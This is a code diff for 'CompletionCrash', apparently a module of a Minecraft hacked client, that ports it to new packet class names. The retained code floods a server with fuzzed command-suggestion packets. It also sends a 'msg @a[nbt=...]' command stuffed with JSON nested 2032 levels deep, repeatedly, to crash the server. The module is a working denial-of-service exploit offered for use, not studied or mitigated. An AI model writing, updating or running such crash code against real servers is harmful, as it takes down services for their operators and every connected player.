@@ -11,7 +11,7 @@ import meteordevelopment.meteorclient.settings.SettingGroup;
 import meteordevelopment.meteorclient.settings.StringSetting;
 import meteordevelopment.meteorclient.systems.modules.Module;
 import meteordevelopment.orbit.EventHandler;
-import net.minecraft.network.packet.c2s.play.RequestCommandCompletionsC2SPacket;
+import net.minecraft.network.protocol.game.ServerboundCommandSuggestionPacket;
 
 
 /**
@@ -82,7 +82,7 @@ public class CompletionCrash extends Module {
             for (int i = 0; i < packets.get(); i++) {
                 String partial = fuzzBase.get() + FUZZ[fuzzIdx % FUZZ.length];
                 fuzzIdx++;
-                mc.player.networkHandler.sendPacket(new RequestCommandCompletionsC2SPacket(completionId++, partial));
+                mc.player.connection.send(new ServerboundCommandSuggestionPacket(completionId++, partial));
             }
             gr.markFired();
             return;
@@ -92,7 +92,7 @@ public class CompletionCrash extends Module {
             String overflow = generateNestedJson(2032);
             String cmd = "msg @a[nbt={PAYLOAD}]".replace("{PAYLOAD}", overflow);
             for (int i = 0; i < packets.get(); i++) {
-                mc.player.networkHandler.sendPacket(new RequestCommandCompletionsC2SPacket(0, cmd));
+                mc.player.connection.send(new ServerboundCommandSuggestionPacket(0, cmd));
             }
             gr.markFired();
             fired = true;
